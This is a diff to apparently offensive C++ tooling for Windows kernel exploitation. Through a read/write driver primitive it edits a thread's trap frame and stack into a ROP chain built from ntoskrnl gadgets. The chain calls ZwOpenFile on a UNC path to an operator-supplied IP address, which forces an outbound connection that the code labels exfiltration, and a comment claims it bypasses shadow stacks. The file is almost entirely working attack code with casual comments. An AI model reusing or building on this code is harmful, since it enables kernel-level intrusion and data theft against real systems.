@@ -1,4 +1,7 @@
 #include "kit.h"
+#include <iostream>
+#include <string>
+using namespace std; //shut up c lords idc i like stds
 
 void Kit::FrameEdit() {
    //this is the exact same as the rop chain setup for the begining. 
@@ -10,10 +13,10 @@ void Kit::FrameEdit() {
     DWORD tid = GetThreadId(getthreadHandle);
     if (getthreadHandle == (HANDLE)-1)
     {
-        printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
+        printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError()); //this has never hit lol but thanks connar mcgar for more code
         return;
     }
-    printf("[+] Created the \"dummy thread\"!\n");
+    printf("[+] Created the dummy thread!\n");
 
     Sleep(50);
 
@@ -23,8 +26,76 @@ void Kit::FrameEdit() {
     UINT64 frameaddr;
     driver.Read(&frameaddr, kthread + offsets.KT_TrapFrame, 0x8);
     printf("stack frame found at: %llx\n", frameaddr);
+    printf("nt (ntoskrnl) is at : %llx\n", offsets.NTOSKRNLbase);
 
-    getchar(); //for debugging and not killing my thread
+    UINT64 scratch = offsets.NTOSKRNLbase + 0xe80000; //where we can write just fine. this is .data of nt
+    string input;
+    printf("Enter target ip or information to xfil to lan\n");
+    getline(cin, input); //grab input plus spaces
+
+    setupFrameEdit(scratch, frameaddr, input.c_str()); //convert to cstring
+    printf("Starting frame editing\n");
+
     ResumeThread(getthreadHandle);
-    printf("thread ended and it worked :) \n");
+    printf(" Run tcpdump on server if this is finishing with no connection.\n");
+    printf("thread ended and payload was sent :) \n");
+}
+
+void Kit::setupFrameEdit(UINT64 scratch, UINT64 stackbase, const char* ipAddress) {
+    wchar_t devPath[512] = { 0 };
+    swprintf(devPath, 512, L"\\Device\\Mup\\%hs\\SYSVOL", ipAddress);
+
+    size_t pathLenBytes = (wcslen(devPath) + 1) * 2;
+    size_t qwordCount = (pathLenBytes + 7) / 8;
+    for (size_t i = 0; i < qwordCount; i++) {
+        driver.Write((scratch + 0x100) + (i * 8), ((UINT64*)devPath)[i]);
+    }
+
+    //update the string length length
+    WORD len = (WORD)(wcslen(devPath) * 2);
+    WORD maxLen = len + 2;
+    UINT64 lengthFlags = ((UINT64)maxLen << 16) | len;
+    driver.Write(scratch + 0x40, lengthFlags);
+
+    driver.Write(scratch + 0x48, scratch + 0x100);     // buffer address
+    driver.Write(scratch + 0x50, 0x30);   //length of string
+    driver.Write(scratch + 0x58, 0);  // root directory
+    driver.Write(scratch + 0x60, scratch + 0x40); // object name
+    driver.Write(scratch + 0x68, 0x240); // object attributes (insensitive)
+    driver.Write(scratch + 0x70, 0);  // security descriptor (null)
+    driver.Write(scratch + 0x78, 0);  // securityqualityofservice(null)
+
+    UINT64 newrsp = stackbase - 0x1000; //aligns stack so we can jump from it.
+    UINT64 returnSlot = newrsp - 0x8;
+    UINT64 pivotGadget = offsets.NTOSKRNLbase + offsets.GADGET_pop_rsp_ret; // pop rsp; ret
+    
+    UINT64 originalRSP = stackbase + 0x190;
+    UINT64 safeResumeRSP = originalRSP + 0x58; //moving stack up a bit so it does not get overwrititen upon resume. 
+
+    driver.Write(returnSlot, pivotGadget);
+    driver.Write(newrsp, safeResumeRSP);
+
+
+    //these are arguments for ZwOpenFile. when call RAX occurs, hardware pushed 8 bytes . 
+    // RSP becomes newrsp - 8. 
+    //ZWopenFile looks for arguments at RSP + 0x28 and +0x30. so we subtract 8 because we are using that call to pivot. 
+    driver.Write(newrsp + 0x20, 0x7);  
+    driver.Write(newrsp + 0x28, 0x0);
+
+
+    // now we edit the actual values of the stack frame 
+    // RCX, RDX, R8, R9 are for ZwOpenFile
+    driver.Write(stackbase + 0x38, scratch + 0x80);      // RCX, setting it to the handle. location
+    driver.Write(stackbase + 0x40, 0x0000000080100000);  // RDX, setting it to desired access. 
+    driver.Write(stackbase + 0x48, scratch + 0x50);      // R8, object attributes section we carved out earlier
+    driver.Write(stackbase + 0x50, scratch + 0x88);      // R9, Status block that does not really matter but we dont want to mangle anything. 
+
+    printf("Might want to bp at jmp rax, first gadget, at %llx\n", offsets.GADGET_jmp_rax+offsets.NTOSKRNLbase);
+    printf("Or set breakpoint at pop rsp; ret (second gadget) at %llx\n\n", offsets.GADGET_pop_rcx_ret + offsets.NTOSKRNLbase);
+
+    //set rax and call rax.
+    driver.Write(stackbase + 0x30, offsets.ZwOpenFile+offsets.NTOSKRNLbase); // rax, immedinatly jump to openfile. 
+    driver.Write(stackbase + 0x168, offsets.NTOSKRNLbase + offsets.GADGET_jmp_rax); //rip, call rax to bypass shadow stacks and get a return address.
+
+    driver.Write(stackbase + 0x180, returnSlot);
 }
